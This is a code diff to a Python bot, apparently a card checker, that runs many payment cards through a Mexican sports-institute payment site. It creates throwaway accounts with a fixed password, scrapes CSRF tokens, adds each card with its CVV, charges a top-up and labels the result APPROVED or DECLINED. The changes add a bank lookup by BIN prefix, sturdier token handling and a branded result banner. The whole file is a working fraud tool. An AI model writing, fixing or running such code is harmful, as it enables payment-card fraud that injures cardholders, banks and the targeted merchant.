@@ -1,6 +1,7 @@
 import logging
 import os
 import random
+import re
 import string
 import time
 from concurrent.futures import ThreadPoolExecutor, as_completed
@@ -21,6 +22,45 @@ logging.basicConfig(
 )
 logger = logging.getLogger(__name__)
 
+# Prefijos BIN frecuentes (6-8 dígitos) para identificar banco y tipo
+BIN_PREFIXES = {
+    "557910": "BANCO SANTANDER MEXICO DEBIT 🇲🇽",
+    "520416": "BANCO SANTANDER MEXICO 🇲🇽",
+    "415231": "BBVA MEXICO DEBIT 🇲🇽",
+    "491566": "BBVA MEXICO CREDIT 🇲🇽",
+    "526794": "BANORTE MEXICO 🇲🇽",
+    "476696": "BANORTE MEXICO 🇲🇽",
+    "549113": "CITIBANAMEX MEXICO 🇲🇽",
+    "402762": "CITIBANAMEX MEXICO 🇲🇽",
+    "518534": "SCOTIABANK MEXICO 🇲🇽",
+    "449854": "HSBC MEXICO 🇲🇽",
+    "521052": "NU MEXICO CREDIT 🇲🇽",
+    "530691": "NU MEXICO CREDIT 🇲🇽",
+    "557907": "SPIN BY OXXO DEBIT 🇲🇽",
+}
+
+
+def detectar_banco_por_bin(tarjeta_raw):
+    digitos = re.sub(r"\D", "", str(tarjeta_raw or ""))
+    if len(digitos) < 6:
+        return "BANCO NO IDENTIFICADO 🇲🇽"
+
+    for longitud in (8, 6):
+        prefijo = digitos[:longitud]
+        if prefijo in BIN_PREFIXES:
+            return BIN_PREFIXES[prefijo]
+
+    if digitos.startswith("4"):
+        return "VISA CARD 🇲🇽"
+    if digitos[:2] in ("51", "52", "53", "54", "55") or (
+        2221 <= int(digitos[:4]) <= 2720
+    ):
+        return "MASTERCARD 🇲🇽"
+    if digitos.startswith(("34", "37")):
+        return "AMERICAN EXPRESS 🇲🇽"
+
+    return "BANCO NO IDENTIFICADO 🇲🇽"
+
 
 class ParkINDEMassBot:
     def __init__(self):
@@ -30,16 +70,15 @@ class ParkINDEMassBot:
     def _init_pool(self):
         for i in range(10):
             s = requests.Session()
+            s.headers.update({"User-Agent": "Mozilla/5.0 (X11; Linux x86_64)"})
             try:
-                s.get(DOMAIN, headers={"User-Agent": "Mozilla/5.0"}, timeout=10)
+                s.get(DOMAIN, timeout=10)
             except Exception:
                 pass
-            ua = "Mozilla/5.0 (Linux; Android 10)"
             self.pool.append(
                 {
                     "idx": i,
                     "sesion": s,
-                    "uas": [ua, "Chrome/Windows"],
                     "lastuse": time.time(),
                 }
             )
@@ -58,27 +97,55 @@ class ParkINDEMassBot:
         name = "Usuario " + str(random.randint(1000, 9999))
         return {"email": email, "nombre": name}
 
+    def _extract_csrf(self, html_bytes):
+        soup = BeautifulSoup(
+            html_bytes.decode("utf-8", errors="ignore"), "html.parser"
+        )
+        for name_attr in ("_csrfToken", "csrf_token", "csrf-token", "_token"):
+            inp = soup.find("input", {"name": name_attr})
+            if inp and inp.get("value"):
+                return inp["value"]
+            meta = soup.find("meta", {"name": name_attr})
+            if meta and meta.get("content"):
+                return meta["content"]
+        return ""
+
+    def _build_ajax_headers(self, token):
+        headers = {
+            "X-Requested-With": "XMLHttpRequest",
+            "Referer": DOMAIN,
+        }
+        if token:
+            headers["X-CSRF-Token"] = token
+            headers["X-XSRF-Token"] = token
+        return headers
+
     def charge_card_via_web_flow(self, carta, mes, ano, cvv, importe=50):
         acct = self._next_acct()
+        banco = detectar_banco_por_bin(carta)
+        ult4 = carta[-4:] if len(carta) >= 4 else "?"
+
         if not acct:
-            return {"estado_oper": "error", "mensaje_servicio": "Pool agotado"}
+            return {
+                "estado_oper": "error",
+                "mensaje_servicio": "Pool agotado",
+                "duracion_seg": 0.0,
+                "tarjetacuatro": ult4,
+                "monto": importe,
+                "banco": banco,
+            }
 
         sesion = acct["sesion"]
         ini_tiempo = time.time()
         status = "unknown"
         rep_msg = ""
-        ult4 = carta[-4:] if len(carta) >= 4 else "?"
 
         try:
             data_cuenta = self._gen_random_data()
 
             # 1. LOGIN / REGISTRO
             resp_login = sesion.get(f"{DOMAIN}/login", timeout=15)
-            soup_login = BeautifulSoup(
-                resp_login.content.decode("utf-8", errors="ignore"), "html.parser"
-            )
-            tag_csrf = soup_login.find("input", {"name": "_csrfToken"})
-            csrf_token = tag_csrf["value"] if tag_csrf else ""
+            csrf_token = self._extract_csrf(resp_login.content)
 
             payload_login = {
                 "_csrfToken": csrf_token,
@@ -86,27 +153,21 @@ class ParkINDEMassBot:
                 "password": "123456",
                 "rememberMe": "on",
             }
-
-            cab_login = {
-                "X-Requested-With": "XMLHttpRequest",
-                "Cookie": "; ".join([f"{c.name}={c.value}" for c in sesion.cookies]),
-                "User-Agent": "Mozilla/5.0 (X11; Linux x86_64)",
-            }
-
-            sesion.post(
+            r_login = sesion.post(
                 f"{DOMAIN}/auth/login",
                 data=payload_login,
-                headers=cab_login,
+                headers=self._build_ajax_headers(csrf_token),
                 timeout=15,
+            )
+            logger.info(
+                "Paso 1 login -> status=%s body=%s",
+                r_login.status_code,
+                r_login.text[:120].replace("\n", " "),
             )
 
             # 2. ASOCIAR TARJETA
             resp_agregar = sesion.get(f"{DOMAIN}/metodo-de-pago/agregar", timeout=15)
-            soup_add = BeautifulSoup(
-                resp_agregar.content.decode("utf-8", errors="ignore"), "html.parser"
-            )
-            tag_csrf_add = soup_add.find("input", {"name": "_csrfToken"})
-            csrf_token_add = tag_csrf_add["value"] if tag_csrf_add else ""
+            csrf_token_add = self._extract_csrf(resp_agregar.content) or csrf_token
 
             params_tarjeta = {
                 "_csrfToken": csrf_token_add,
@@ -118,29 +179,22 @@ class ParkINDEMassBot:
                 "codigoCVV": cvv,
                 "descripcion": "Cliente Nuevo",
             }
-
-            cab_tarjeta = {
-                "X-Requested-With": "XMLHttpRequest",
-                "Cookie": "; ".join([f"{c.name}={c.value}" for c in sesion.cookies]),
-                "User-Agent": "Mozilla/5.0 (X11; Linux x86_64)",
-            }
-
-            sesion.post(
+            r_tarjeta = sesion.post(
                 f"{DOMAIN}/rest/card/addCard",
                 data=params_tarjeta,
-                headers=cab_tarjeta,
+                headers=self._build_ajax_headers(csrf_token_add),
                 timeout=15,
             )
-
-            # 3. CARGA DE SALDO (CORREGIDO PARA EVITAR CSRF MISMATCH)
-            resp_balance_page = sesion.get(f"{DOMAIN}/balance", timeout=15)
-            soup_balance = BeautifulSoup(
-                resp_balance_page.content.decode("utf-8", errors="ignore"),
-                "html.parser",
+            logger.info(
+                "Paso 2 addCard -> status=%s body=%s",
+                r_tarjeta.status_code,
+                r_tarjeta.text[:120].replace("\n", " "),
             )
-            tag_csrf_balance = soup_balance.find("input", {"name": "_csrfToken"})
+
+            # 3. CARGA DE SALDO
+            resp_balance_page = sesion.get(f"{DOMAIN}/balance", timeout=15)
             csrf_token_final = (
-                tag_csrf_balance["value"] if tag_csrf_balance else csrf_token_add
+                self._extract_csrf(resp_balance_page.content) or csrf_token_add
             )
 
             body_cargo = {
@@ -148,13 +202,16 @@ class ParkINDEMassBot:
                 "valorMontaRecarga": str(importe),
                 "recargaSeleccion": "personalizada",
             }
-
-            req_headeres_extra = cab_tarjeta.copy()
             r_resul = sesion.post(
                 f"{DOMAIN}/balance",
                 json=body_cargo,
-                headers=req_headeres_extra,
+                headers=self._build_ajax_headers(csrf_token_final),
                 timeout=15,
+            )
+            logger.info(
+                "Paso 3 balance -> status=%s body=%s",
+                r_resul.status_code,
+                r_resul.text[:150].replace("\n", " "),
             )
 
             if r_resul.status_code == 200 and (
@@ -162,34 +219,33 @@ class ParkINDEMassBot:
                 or "confirma" in r_resul.text.lower()
             ):
                 status = "success"
-                rep_msg = "Pago confirmado por sistema"
-            elif "error" in r_resul.text.lower():
+                rep_msg = "Pago confirmado por sistema."
+            elif "error" in r_resul.text.lower() or r_resul.status_code >= 400:
                 status = "failed"
-                rep_msg = r_resul.text[:150]
+                rep_msg = r_resul.text.strip()[:150]
             else:
                 status = "unknown"
                 rep_msg = (
-                    "Estado no claro"
+                    "Estado no claro."
                     if len(r_resul.text) < 10
-                    else r_resul.text[:100]
+                    else r_resul.text.strip()[:100]
                 )
 
         except Exception as exep:
             status = "failed"
             base_msg = rep_msg if rep_msg else str(exep)
-            rep_msg = f"{base_msg}, falló el escaneo"
+            rep_msg = f"{base_msg}, falló el escaneo."
 
-        duracion_segundos = round(time.time() - ini_tiempo, 1)
+        duracion_segundos = round(time.time() - ini_tiempo, 2)
 
-        d_resp = {
+        return {
             "estado_oper": status,
             "mensaje_servicio": rep_msg,
-            "tiempo_real_duran": f"{round(duracion_segundos)}segundo(s)",
+            "duracion_seg": duracion_segundos,
             "tarjetacuatro": ult4,
             "monto": importe,
+            "banco": banco,
         }
-
-        return d_resp
 
     def proc_arch(self, txt_cuerpo_raw, amount):
         ls_respuestas = []
@@ -229,29 +285,49 @@ user_selected_amount = {}
 #####################################################
 
 
+def _formatear_tiempo(segundos):
+    try:
+        val = float(segundos)
+        return f"{val:05.2f} s"
+    except Exception:
+        return "00.00 s"
+
+
 def construir_salida_grafica(detalles_generales, etiqueta_origen):
     estado = detalles_generales.get("estado_oper")
     if estado == "success":
-        emoji = "[VERDE OK]"
+        encabezado = "🟢 TRANSACCIÓN · CHARGED APPROVED"
+        estado_txt = "APPROVED"
     elif estado == "failed":
-        emoji = "[ROJO FALLO]"
+        encabezado = "🔴 TRANSACCIÓN · CHARGED FAILED"
+        estado_txt = "DECLINED"
     else:
-        emoji = "[AMBER PENDIENTE]"
+        encabezado = "🟡 TRANSACCIÓN · CHARGED PENDING"
+        estado_txt = "UNKNOWN"
 
-    mensaje_op = detalles_generales.get("mensaje_servicio", "").replace('"', "")
-    tiempo = detalles_generales.get("tiempo_real_duran", "?")
+    mensaje_op = (
+        detalles_generales.get("mensaje_servicio", "Sin respuesta")
+        .replace("\n", " ")
+        .strip()
+    )
+    tiempo = _formatear_tiempo(detalles_generales.get("duracion_seg", 0))
     monto = detalles_generales.get("monto", 50)
+    banco = detalles_generales.get("banco") or detectar_banco_por_bin(
+        etiqueta_origen
+    )
 
     return (
-        f"{emoji}_OPERACION · ESTADO ACTUALMENTE:{estado} "
-        f"💳 DATOSTARJETA: {etiqueta_origen} "
-        f'💰 VALORAPORTADA: "${monto} PESOS_MEX$" '
-        f"🏛️ ORIGEN_BANCARIO: BANCO NO IDENTIFICADO_GERAL "
-        f"🧾 SISTEMA_TECNOLOGICO: INSTITUCIO_DEPORTES_ESTATALES "
-        f'🕒 TIEMPO_USADO: "{tiempo}" '
-        f'🌍 OPERATIVO: "{mensaje_op}"\n'
-        f'🗨️ ALERTAS/COMENTARIOS_DEL_PROCESAMIENTO:\n" MensajeDetallesAdicionalesInformativos "\n'
-        f" 🎖️ © CERVANDO PRIORIDAD 1 C.D.P.S (CDPS009) "
+        f"{encabezado}\n"
+        f"━━━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"💳 Tarjeta: {etiqueta_origen}\n"
+        f"💰 Importe: ${monto} MXN\n"
+        f"🏦 Banco: {banco}\n"
+        f"🌐 Gateway: INDE\n"
+        f"⏰ Tiempo: {tiempo}\n"
+        f"📡 Estado: {estado_txt}\n"
+        f"📇 Respuesta: {mensaje_op}\n\n"
+        f"━━━━━━━━━━━━━━━━━━━━━━\n"
+        f"   🗯 G.T.A THE FATHERBOT 🗯"
     )
 
 
